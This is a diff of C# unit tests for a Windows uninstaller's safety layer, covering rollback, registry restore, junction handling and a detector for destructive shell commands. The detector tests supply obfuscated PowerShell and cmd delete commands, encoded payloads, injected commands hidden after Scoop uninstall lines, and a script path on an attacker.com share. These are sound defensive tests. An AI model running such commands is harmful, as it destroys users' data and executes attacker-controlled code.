+    [Fact]
+    public void RollbackTrash_SameVolumeLockedFileLeavesDirectoryCompletelyIntact()
+    {
+        var testRoot = Path.Combine(SafetyGate.SandboxDir, "locked_samevol_" + Guid.NewGuid().ToString("N")[..8]);
+        var appDir = Path.Combine(testRoot, "LiveApp");
+        var trashDir = Path.Combine(testRoot, "trash_batch");
+        var unlockedFile = Path.Combine(appDir, "keep_me.dat");
+        var lockedFile = Path.Combine(appDir, "running.exe");
+
+        Directory.CreateDirectory(appDir);
+        Directory.CreateDirectory(trashDir);
+        File.WriteAllText(unlockedFile, "MUST_SURVIVE_INTACT");
+        File.WriteAllText(lockedFile, "RUNNING_IMAGE");
+
+        try
+        {
+            // 模拟正在运行的 Windows EXE：允许只读共享（可被 File.Copy 读），但阻止重命名/删除
+            using (new FileStream(lockedFile, FileMode.Open, FileAccess.Read, FileShare.Read))
+            {
+                var moved = RollbackTrashService.MovePathToTrash(appDir, trashDir, 1, out var saved, out _, allowReal: false);
+                Assert.False(moved);
+                Assert.Equal(string.Empty, saved);
+                // 同盘原子移动失败后绝不可退回复制+删除半毁原目录！
+                Assert.True(File.Exists(unlockedFile), "Unlocked sibling file must remain completely untouched!");
+                Assert.Equal("MUST_SURVIVE_INTACT", File.ReadAllText(unlockedFile));
+                Assert.True(File.Exists(lockedFile));
+            }
+        }
+        finally
+        {
+            RollbackTrashService.RemoveDirectorySafe(testRoot);
+        }
+    }
+
+    [Fact]
+    public void RegBackupAndTrash_FailsClosedOnCorruptedSnapshotsInvalidViewEmptyKeysAndMismatchedRegValue()
+    {
+        var testRoot = Path.Combine(SafetyGate.SandboxDir, "failclosed_snap_" + Guid.NewGuid().ToString("N")[..8]);
+        var batchDir = Path.Combine(testRoot, "batch");
+        Directory.CreateDirectory(batchDir);
+
+        var emptyKeysFile = Path.Combine(testRoot, "empty_keys.regbak.json");
+        var badViewFile = Path.Combine(testRoot, "bad_view.regbak.json");
+        var nullPayloadFile = Path.Combine(testRoot, "null_payload.regbak.json");
+        var mfPath = Path.Combine(batchDir, "manifest.json");
+        const string regTarget = @"HKEY_CURRENT_USER\Software\OpenUninstall\tests\failclosed_snap_target";
+
+        try
+        {
+            RegBackupService.DeleteKeyTree(regTarget);
+
+            File.WriteAllText(emptyKeysFile, """
+            { "format": 2, "rootKey": "HKEY_CURRENT_USER\\Software\\OpenUninstall\\tests\\failclosed_snap_target", "keys": [] }
+            """);
+            Assert.False(RegBackupService.RestoreBackup(emptyKeysFile, apply: true, allowReal: false).Ok);
+
+            File.WriteAllText(badViewFile, """
+            {
+              "format": 2,
+              "rootKey": "HKEY_CURRENT_USER\\Software\\OpenUninstall\\tests\\failclosed_snap_target",
+              "view": "Registry999",
+              "keys": [ { "relativePath": "", "values": [] } ]
+            }
+            """);
+            Assert.False(RegBackupService.RestoreBackup(badViewFile, apply: true, allowReal: false).Ok);
+
+            File.WriteAllText(nullPayloadFile, """
+            {
+              "format": 2,
+              "rootKey": "HKEY_CURRENT_USER\\Software\\OpenUninstall\\tests\\failclosed_snap_target",
+              "keys": [ { "relativePath": "", "values": [ { "name": "s", "kind": "String", "stringValue": null } ] } ]
+            }
+            """);
+            Assert.False(RegBackupService.RestoreBackup(nullPayloadFile, apply: true, allowReal: false).Ok);
+            Assert.False(RegBackupService.KeyExists(regTarget));
+
+            // manifest 中 regValue 的 ValueName 与 SavedRegValue.Name 不一致或负载为空：预演与真实还原均须失败
+            var mf = new RollbackTrashService.TrashManifest
+            {
+                Created = DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss"),
+                TargetName = "BadRegValTest",
+                TrashDir = batchDir,
+                Items = new List<RollbackTrashService.ManifestEntry>
+                {
+                    new()
+                    {
+                        Kind = "regValue",
+                        OriginalPath = regTarget,
+                        ValueName = "ExpectedName",
+                        SavedRegValue = new RegBackupService.RegValueSnapshot { Name = "DifferentName", Kind = "String", StringValue = "x" }
+                    },
+                    new()
+                    {
+                        Kind = "regValue",
+                        OriginalPath = regTarget,
+                        ValueName = "NullBin",
+                        SavedRegValue = new RegBackupService.RegValueSnapshot { Name = "NullBin", Kind = "Binary", Base64Value = null }
+                    }
+                }
+            };
+            RollbackTrashService.SaveManifest(mfPath, mf);
+
+            var dry = RollbackTrashService.RestoreBatch(mfPath, apply: false, allowReal: false);
+            Assert.False(dry.Ok);
+            Assert.Equal(2, dry.Failed);
+            var applyRes = RollbackTrashService.RestoreBatch(mfPath, apply: true, allowReal: false);
+            Assert.False(applyRes.Ok);
+            Assert.Equal(2, applyRes.Failed);
+            Assert.False(RegBackupService.KeyExists(regTarget));
+        }
+        finally
+        {
+            RegBackupService.DeleteKeyTree(regTarget);
+            RollbackTrashService.RemoveDirectorySafe(testRoot);
+        }
+    }
+
+    [Fact]
+    public void BcuEngine_BlocksPowerShellDeleteAndClassifiesSystemComponentsAsCritical()
+    {
+        // PowerShell 破坏性删除命令必须被识别拦截，同时放行正规 Scoop 脚本
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""Remove-Item -Recurse -Force C:\App"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("pwsh", @"-c ""rm -r -fo 'C:\App'"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete(@"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", @"-c ri C:\App"));
+        Assert.False(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq"));
+
+        // 带 .exe 裸系统命令解析
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"msiexec.exe /I {11111111-2222-3333-4444-555555555555}", out var msiExe, out var msiArgs));
+        Assert.Equal("msiexec.exe", msiExe);
+        Assert.Contains("{11111111-2222-3333-4444-555555555555}", msiArgs);
+
+        // SystemComponent 与 Windows\SystemApps 必须被判为 critical（禁止静默卸载且强制风险确认）
+        var (sysLvl, _) = BcuEngineService.ClassifyAppRisk(new ApplicationUninstallerEntry
+        {
+            DisplayName = "StartMenuExperienceHost",
+            SystemComponent = true,
+            IsProtected = false
+        });
+        var (winAppLvl, _) = BcuEngineService.ClassifyAppRisk(new ApplicationUninstallerEntry
+        {
+            DisplayName = "Windows Shell App",
+            InstallLocation = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.Windows), "SystemApps", "Microsoft.Windows.Search"),
+            SystemComponent = false,
+            IsProtected = false
+        });
+        Assert.Equal("critical", sysLvl);
+        Assert.Equal("critical", winAppLvl);
+    }
+
+    [Fact]
+    public void BcuEngine_PruneNestedSelectionsDeduplicatesAndDoesNotSwallowUnderBlockedParent()
+    {
+        var sb = SafetyGate.SandboxDir;
+        var appRoot = Path.Combine(sb, "prune_app");
+        var appSub = Path.Combine(appRoot, "sub");
+        var appFile = Path.Combine(appSub, "data.bin");
+        var sibling = Path.Combine(sb, "prune_app_sibling");
+
+        static JunkItemDto MakeJunk(string id, string kind, string path, bool safetyAllowed, string valueName = "") => new()
+        {
+            Id = id,
+            Kind = kind,
+            KindLabel = kind,
+            Path = path,
+            ValueName = valueName,
+            Confidence = "Good",
+            ConfidenceLabel = "高",
+            SafetyAllowed = safetyAllowed
+        };
+
+        var items = new List<(string Id, JunkItemDto Dto, UninstallTools.Junk.Containers.IJunkResult? Raw)>
+        {
+            // 故意乱序输入（子项在前、父项在后），验证排序与归并逻辑
+            ("child_file", MakeJunk("child_file", "file", appFile, true), null),
+            ("child_dir", MakeJunk("child_dir", "dir", appSub, true), null),
+            ("dup_parent", MakeJunk("dup_parent", "dir", appRoot + "\\", true), null),
+            ("parent_dir", MakeJunk("parent_dir", "dir", appRoot, true), null),
+            ("sibling_dir", MakeJunk("sibling_dir", "dir", sibling, true), null),
+
+            // 父目录 SafetyAllowed=false 时绝不可吞掉其下合法子项
+            ("blocked_parent", MakeJunk("blocked_parent", "dir", @"C:\Users\DemoUser\AppData\Local", false), null),
+            ("allowed_child", MakeJunk("allowed_child", "dir", @"C:\Users\DemoUser\AppData\Local\OldUninstalledApp", true), null),
+            ("allowed_grandchild", MakeJunk("allowed_grandchild", "file", @"C:\Users\DemoUser\AppData\Local\OldUninstalledApp\cache.dat", true), null),
+
+            // 注册表：短别名子键归入完整父键、且被拦截父键不吞掉合法子键
+            ("blocked_reg", MakeJunk("blocked_reg", "regKey", @"HKEY_CURRENT_USER\Software", false), null),
+            ("allowed_reg", MakeJunk("allowed_reg", "regKey", @"HKEY_CURRENT_USER\Software\OldUninstalledApp", true), null),
+            ("sub_reg_alias", MakeJunk("sub_reg_alias", "regKey", @"HKCU\Software\OldUninstalledApp\Sub", true), null),
+            ("sub_reg_val", MakeJunk("sub_reg_val", "regValue", @"HKCU\Software\OldUninstalledApp\Sub", true, "Token"), null)
+        };
+
+        var pruned = BcuEngineService.PruneNestedSelections(items);
+
+        // 应保留 6 个顶层项：parent_dir（或 dup_parent 之一）、sibling_dir、blocked_parent、allowed_child、blocked_reg、allowed_reg
+        Assert.Equal(6, pruned.Count);
+
+        var keptRoot = pruned.Single(x => SafetyGate.CanonicalizePath(x.Dto.Path).Equals(SafetyGate.CanonicalizePath(appRoot), StringComparison.OrdinalIgnoreCase));
+        Assert.Equal(3, keptRoot.CoveredChildIds.Count);
+        Assert.Contains("child_dir", keptRoot.CoveredChildIds);
+        Assert.Contains("child_file", keptRoot.CoveredChildIds);
+        Assert.Contains(keptRoot.Id == "parent_dir" ? "dup_parent" : "parent_dir", keptRoot.CoveredChildIds);
+
+        var keptSibling = pruned.Single(x => x.Id == "sibling_dir");
+        Assert.Empty(keptSibling.CoveredChildIds);
+
+        var keptBlockedDir = pruned.Single(x => x.Id == "blocked_parent");
+        Assert.Empty(keptBlockedDir.CoveredChildIds);
+
+        var keptAllowedChild = pruned.Single(x => x.Id == "allowed_child");
+        Assert.Single(keptAllowedChild.CoveredChildIds);
+        Assert.Contains("allowed_grandchild", keptAllowedChild.CoveredChildIds);
+
+        var keptBlockedReg = pruned.Single(x => x.Id == "blocked_reg");
+        Assert.Empty(keptBlockedReg.CoveredChildIds);
+
+        var keptAllowedReg = pruned.Single(x => x.Id == "allowed_reg");
+        Assert.Equal(2, keptAllowedReg.CoveredChildIds.Count);
+        Assert.Contains("sub_reg_alias", keptAllowedReg.CoveredChildIds);
+        Assert.Contains("sub_reg_val", keptAllowedReg.CoveredChildIds);
+
+        // 同一规范路径若同时存在 SafetyAllowed=true 与 SafetyAllowed=false，必须按 Fail-Closed 保留拦截态且不吞并子项；
+        // 多个无法规范化的空/非法路径不得互相误碰撞去重
+        var conflictParent = Path.Combine(sb, "conflict_parent");
+        var conflictChild = Path.Combine(conflictParent, "child.txt");
+        var edgeItems = new List<(string Id, JunkItemDto Dto, UninstallTools.Junk.Containers.IJunkResult? Raw)>
+        {
+            ("dup_allow", MakeJunk("dup_allow", "dir", conflictParent, true), null),
+            ("dup_block", MakeJunk("dup_block", "dir", conflictParent + "\\", false), null),
+            ("conflict_child", MakeJunk("conflict_child", "file", conflictChild, true), null),
+            ("bad_path_1", MakeJunk("bad_path_1", "file", "bad\0path1", false), null),
+            ("bad_path_2", MakeJunk("bad_path_2", "file", "bad\0path2", false), null)
+        };
+        var edgePruned = BcuEngineService.PruneNestedSelections(edgeItems);
+        Assert.Equal(4, edgePruned.Count);
+        var keptConflict = edgePruned.Single(x => x.Id == "dup_block");
+        Assert.False(keptConflict.Dto.SafetyAllowed);
+        Assert.Single(keptConflict.CoveredChildIds);
+        Assert.Contains("dup_allow", keptConflict.CoveredChildIds);
+        Assert.Contains(edgePruned, x => x.Id == "conflict_child");
+        Assert.Contains(edgePruned, x => x.Id == "bad_path_1");
+        Assert.Contains(edgePruned, x => x.Id == "bad_path_2");
+    }
+
+    [Fact]
+    public void SafetyGate_BlocksExplorerShellMenuContainersAndFailsClosedOnCircularReparsePoints()
+    {
+        // 1. Explorer 右键菜单容器键与默认空值必须永久拦截
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCR\Directory\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCR\*\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\Directory\Background\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\Directory\Background", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCU\SOFTWARE\Classes\Folder\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCR\Drive\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCR\AllFilesystemObjects\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCR\Applications", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Wow6432Node\Classes\Directory\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKCR\Directory\shell", "", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKLM\SOFTWARE\Classes\Directory\Background\shell", "", true).Allowed);
+
+        // 其下特定已卸载应用的子键在 allowReal=true 时仍正常放行
+        Assert.True(SafetyGate.CheckRegistryKey(@"HKCR\Directory\shell\MyUninstalledApp", true).Allowed);
+        Assert.True(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\Directory\Background\shell\MyUninstalledApp", true).Allowed);
+        Assert.True(SafetyGate.CheckRegistryKey(@"HKCR\*\shell\MyUninstalledApp", true).Allowed);
+        Assert.True(SafetyGate.CheckRegistryKey(@"HKCR\Applications\MyUninstalledApp.exe", true).Allowed);
+
+        // 2. 循环重解析点（loopA <-> loopB）与不可解析重解析点（含 Volume{GUID}/GLOBALROOT/多跳）上 CheckPath / TryResolveFinalPath / RestoreBatch 严格 Fail-Closed
+        var testRoot = Path.Combine(SafetyGate.SandboxDir, "circular_reparse_" + Guid.NewGuid().ToString("N")[..8]);
+        var loopA = Path.Combine(testRoot, "loopA");
+        var loopB = Path.Combine(testRoot, "loopB");
+        var danglingWin = Path.Combine(testRoot, "dangling_win");
+        var globWin = Path.Combine(testRoot, "glob_win");
+        var volWinNonEx = Path.Combine(testRoot, "vol_win_nonex");
+        var hopToVol = Path.Combine(testRoot, "hop_to_vol");
+        var batchDir = Path.Combine(testRoot, "batch");
+        var batchLoopA = Path.Combine(batchDir, "saved_loopA");
+        var batchLoopB = Path.Combine(batchDir, "saved_loopB");
+        var savedGood = Path.Combine(batchDir, "1_good.txt");
+        var mfPath = Path.Combine(batchDir, "manifest.json");
+        Directory.CreateDirectory(batchDir);
+
+        try
+        {
+            void MakeJunction(string link, string target)
+            {
+                var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", $"/c mklink /J \"{link}\" \"{target}\"")
+                {
+                    UseShellExecute = false,
+                    CreateNoWindow = true
+                };
+                using var p = System.Diagnostics.Process.Start(psi)!;
+                p.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+
+            string GetSystemVolumeGuidPrefix()
+            {
+                try
+                {
+                    var psi = new System.Diagnostics.ProcessStartInfo("mountvol.exe", @"C:\ /L")
+                    {
+                        UseShellExecute = false,
+                        CreateNoWindow = true,
+                        RedirectStandardOutput = true
+                    };
+                    using var p = System.Diagnostics.Process.Start(psi)!;
+                    var outText = p.StandardOutput.ReadToEnd().Trim();
+                    p.WaitForExit(5000);
+                    if (p.ExitCode == 0 && outText.StartsWith(@"\\?\Volume{", StringComparison.OrdinalIgnoreCase))
+                        return outText.EndsWith('\\') ? outText : outText + "\\";
+                }
+                catch { }
+                return @"\\?\Volume{11111111-2222-3333-4444-555555555555}\";
+            }
+
+            var volPrefix = GetSystemVolumeGuidPrefix();
+            MakeJunction(loopA, loopB);
+            MakeJunction(loopB, loopA);
+            MakeJunction(danglingWin, @"C:\Windows\NonExistentRedTeamDir_" + Guid.NewGuid().ToString("N")[..8]);
+            MakeJunction(globWin, @"\\?\GLOBALROOT\Device\HarddiskVolume1\Windows");
+            MakeJunction(volWinNonEx, volPrefix + @"Windows\NonExistentVolDir_" + Guid.NewGuid().ToString("N")[..8]);
+            MakeJunction(hopToVol, volWinNonEx);
+            MakeJunction(batchLoopA, batchLoopB);
+            MakeJunction(batchLoopB, batchLoopA);
+            File.WriteAllText(savedGood, "payload");
+
+            Assert.True(SafetyGate.IsReparsePoint(loopA));
+            Assert.False(SafetyGate.TryResolveFinalPath(loopA, out var resolvedLeaf));
+            Assert.Equal(string.Empty, resolvedLeaf);
+            Assert.False(SafetyGate.TryResolveFinalPath(Path.Combine(loopA, "sub", "target.txt"), out var resolvedChild));
+            Assert.Equal(string.Empty, resolvedChild);
+            Assert.Equal(string.Empty, SafetyGate.ResolveFinalPath(loopA));
+
+            // 通过循环重解析点、悬空 Windows 联接点、GLOBALROOT 联接点、Volume{GUID} 悬空联接点及多跳联接点均须严格 Fail-Closed
+            Assert.False(SafetyGate.CheckPath(Path.Combine(loopA, "target.txt"), allowReal: true).Allowed);
+            Assert.False(SafetyGate.CheckPath(Path.Combine(loopA, "target.txt"), allowReal: false).Allowed);
+            Assert.False(SafetyGate.CheckPath(Path.Combine(danglingWin, "target.txt"), allowReal: true).Allowed);
+            Assert.False(SafetyGate.CheckPath(Path.Combine(danglingWin, "target.txt"), allowReal: false).Allowed);
+
+            Assert.False(SafetyGate.TryResolveFinalPath(Path.Combine(globWin, "System32", "cmd.exe"), out var globResolved));
+            Assert.Equal(string.Empty, globResolved);
+            Assert.False(SafetyGate.CheckPath(Path.Combine(globWin, "System32", "cmd.exe"), allowReal: true).Allowed);
+
+            Assert.False(SafetyGate.TryResolveFinalPath(Path.Combine(volWinNonEx, "evil.txt"), out var volResolved));
+            Assert.Equal(string.Empty, volResolved);
+            Assert.False(SafetyGate.CheckPath(Path.Combine(volWinNonEx, "evil.txt"), allowReal: true).Allowed);
+
+            Assert.False(SafetyGate.TryResolveFinalPath(Path.Combine(hopToVol, "evil.txt"), out var hopResolved));
+            Assert.Equal(string.Empty, hopResolved);
+            Assert.False(SafetyGate.CheckPath(Path.Combine(hopToVol, "evil.txt"), allowReal: true).Allowed);
+
+            // RollbackTrashService.RestoreBatch 对目标路径或备份源路径经过循环/Volume GUID 重解析点的条目均严格 Fail-Closed
+            var mf = new RollbackTrashService.TrashManifest
+            {
+                Created = DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss"),
+                TargetName = "CircularReparseRestoreTest",
+                TrashDir = batchDir,
+                Items = new List<RollbackTrashService.ManifestEntry>
+                {
+                    new() { Kind = "file", OriginalPath = Path.Combine(loopA, "out.txt"), SavedPath = savedGood },
+                    new() { Kind = "file", OriginalPath = Path.Combine(testRoot, "normal_out.txt"), SavedPath = Path.Combine(batchLoopA, "in.txt") },
+                    new() { Kind = "file", OriginalPath = Path.Combine(volWinNonEx, "escaped.txt"), SavedPath = savedGood }
+                }
+            };
+            RollbackTrashService.SaveManifest(mfPath, mf);
+
+            var res = RollbackTrashService.RestoreBatch(mfPath, apply: true, allowReal: false);
+            Assert.False(res.Ok);
+            Assert.Equal(0, res.Restored);
+            Assert.Equal(3, res.Failed);
+        }
+        finally
+        {
+            RollbackTrashService.RemoveDirectorySafe(hopToVol);
+            RollbackTrashService.RemoveDirectorySafe(volWinNonEx);
+            RollbackTrashService.RemoveDirectorySafe(globWin);
+            RollbackTrashService.RemoveDirectorySafe(loopA);
+            RollbackTrashService.RemoveDirectorySafe(loopB);
+            RollbackTrashService.RemoveDirectorySafe(danglingWin);
+            RollbackTrashService.RemoveDirectorySafe(batchLoopA);
+            RollbackTrashService.RemoveDirectorySafe(batchLoopB);
+            RollbackTrashService.RemoveDirectorySafe(testRoot);
+        }
+    }
+
+    [Fact]
+    public void BcuEngine_HardensPowerShellScoopChecksAndExampleComOfflineParsing()
+    {
+        // 1. PowerShell 混淆编码命令、.NET IO 删除方法、模块限定符及 cmd 嵌套调用必须全部被拦截
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", "-NoProfile -EncodedCommand UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", "-NoProfile -enc UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"""-enc"" UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"""-EncodedCommand"" UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("pwsh.exe", "-NoProfile -ec UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell", "-e UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", "/EncodedCommand UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", "\u2013enc UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""[System.IO.Directory]::Delete('C:\App', $true)"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""[IO.Directory]::Delete('C:\App')"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""[System.IO.Directory]::'Delete'('C:\App', $true)"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""(New-Object System.IO.DirectoryInfo 'C:\App').Delete($true)"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""[System.IO.DirectoryInfo]::new('C:\App').Delete($true)"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("pwsh", @"-c ""[System.IO.File]::Delete('C:\App\a.exe')"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("pwsh", @"-c ""[IO.File]::Delete('C:\App\a.exe')"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-c ""R`emove-Item -Recurse C:\App"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""Microsoft.PowerShell.Management\Remove-Item -Recurse C:\App"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("cmd.exe", @"/c powershell.exe -NoProfile -enc UwB0AGEAcgB0AA=="));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("cmd.exe", @"/c powershell.exe -c ""Remove-Item -Recurse -Force C:\App"""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("cmd.exe", @"/c d^e^l /f /s /q C:\App"));
+
+        // 2. 带命令注入/混淆/UNC/路径穿越/非 Scoop 来源的伪装 Scoop 命令必须被双重拒绝
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq; Remove-Item -Recurse -Force C:\App"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq; calc.exe"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq | Out-Null"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq & del C:\App"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", "-NoProfile -ex unrestricted \"C:\\Users\\me\\scoop\\shims\\scoop.ps1\" uninstall jq\nRemove-Item C:\\App"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", "-NoProfile -ex unrestricted \"C:\\Users\\me\\scoop\\shims\\scoop.ps1\" uninstall jq`nRemove-Item C:\\App"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall $(Remove-Item C:\App)"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -enc UwB0AGEAcgB0AA== ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -Command ""Remove-Item C:\App"" # scoop.ps1 uninstall jq"));
+
+        var maliciousScoop1 = new ApplicationUninstallerEntry
+        {
+            InstallLocation = @"C:\Users\me\scoop\apps\evil",
+            UninstallString = @"powershell.exe -NoProfile -Command ""scoop; Remove-Item -Recurse C:\App"""
+        };
+        var maliciousScoop2 = new ApplicationUninstallerEntry
+        {
+            InstallLocation = @"C:\Users\me\scoop\apps\evil",
+            UninstallString = @"powershell.exe -NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall evil",
+            QuietUninstallString = @"powershell.exe -NoProfile -enc UwB0AGEAcgB0AA=="
+        };
+        var maliciousScoopUnc = new ApplicationUninstallerEntry
+        {
+            RegistryPath = @"HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Uninstall\FakeScoop",
+            InstallLocation = @"C:\Users\victim\Downloads\FakeApp",
+            UninstallString = @"powershell.exe -NoProfile -File ""\\attacker.com\share\scoop.ps1"" uninstall fake"
+        };
+        var maliciousScoopLocalSpoof = new ApplicationUninstallerEntry
+        {
+            RegistryPath = @"HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Uninstall\FakeScoop2",
+            InstallLocation = @"C:\Users\victim\Downloads\FakeApp",
+            UninstallString = @"powershell.exe -NoProfile -File ""C:\Users\victim\Downloads\scoop.ps1"" uninstall fake"
+        };
+        var maliciousScoopTraversal = new ApplicationUninstallerEntry
+        {
+            InstallLocation = @"C:\Users\me\scoop\apps\fake",
+            UninstallString = @"powershell.exe -NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\..\..\Downloads\scoop.ps1"" uninstall fake"
+        };
+        var maliciousScoopFlagPkg = new ApplicationUninstallerEntry
+        {
+            InstallLocation = @"C:\Users\me\scoop\apps\fake",
+            UninstallString = @"powershell.exe -NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall -p"
+        };
+        Assert.False(BcuEngineService.IsScoopUninstallEntry(maliciousScoop1));
+        Assert.False(BcuEngineService.IsScoopUninstallEntry(maliciousScoop2));
+        Assert.False(BcuEngineService.IsScoopUninstallEntry(maliciousScoopUnc));
+        Assert.False(BcuEngineService.IsScoopUninstallEntry(maliciousScoopLocalSpoof));
+        Assert.False(BcuEngineService.IsScoopUninstallEntry(maliciousScoopTraversal));
+        Assert.False(BcuEngineService.IsScoopUninstallEntry(maliciousScoopFlagPkg));
+
+        // 3. 正规 Scoop 卸载命令继续放行（含包名恰好为 rm / 带 --global 参数场景）
+        Assert.False(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq"));
+        Assert.False(BcuEngineService.IsDangerousShellDelete("pwsh.exe", @"-NoProfile -ExecutionPolicy Bypass -File ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall git --global"));
+        Assert.False(BcuEngineService.IsDangerousShellDelete("powershell.exe", @"-NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall rm"));
+
+        var validScoop = new ApplicationUninstallerEntry
+        {
+            InstallLocation = @"C:\Users\me\scoop\apps\jq",
+            UninstallString = @"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoProfile -ex unrestricted ""C:\Users\me\scoop\shims\scoop.ps1"" uninstall jq"
+        };
+        Assert.True(BcuEngineService.IsScoopUninstallEntry(validScoop));
+
+        // 4. 文件夹名含 .com 的离线未加引号卸载路径必须正确解析，同时不误合并主可执行文件后的相对路径参数
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\Example.com Client\uninstall.exe /S", out var exExe, out var exArgs));
+        Assert.Equal(@"C:\Program Files\Example.com Client\uninstall.exe", exExe);
+        Assert.Equal("/S", exArgs);
+
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\Example.com Foo Bar\Sub\uninstall.exe /VERYSILENT", out var exExe2, out var exArgs2));
+        Assert.Equal(@"C:\Program Files\Example.com Foo Bar\Sub\uninstall.exe", exExe2);
+        Assert.Equal("/VERYSILENT", exArgs2);
+
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\Example.com - Client\uninstall.exe /S", out var exExeDash, out var exArgsDash));
+        Assert.Equal(@"C:\Program Files\Example.com - Client\uninstall.exe", exExeDash);
+        Assert.Equal("/S", exArgsDash);
+
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\Example.com App - Pro\uninstall.exe /S", out var exExeDash2, out var exArgsDash2));
+        Assert.Equal(@"C:\Program Files\Example.com App - Pro\uninstall.exe", exExeDash2);
+        Assert.Equal("/S", exArgsDash2);
+
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\Example.com Client\uninstall.exe /target C:\Other\helper.exe", out var exExe3, out var exArgs3));
+        Assert.Equal(@"C:\Program Files\Example.com Client\uninstall.exe", exExe3);
+        Assert.Equal(@"/target C:\Other\helper.exe", exArgs3);
+
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"D:\FakeApp\wrapper.exe run scripts\clean.bat", out var wrapExe, out var wrapArgs));
+        Assert.Equal(@"D:\FakeApp\wrapper.exe", wrapExe);
+        Assert.Equal(@"run scripts\clean.bat", wrapArgs);
+
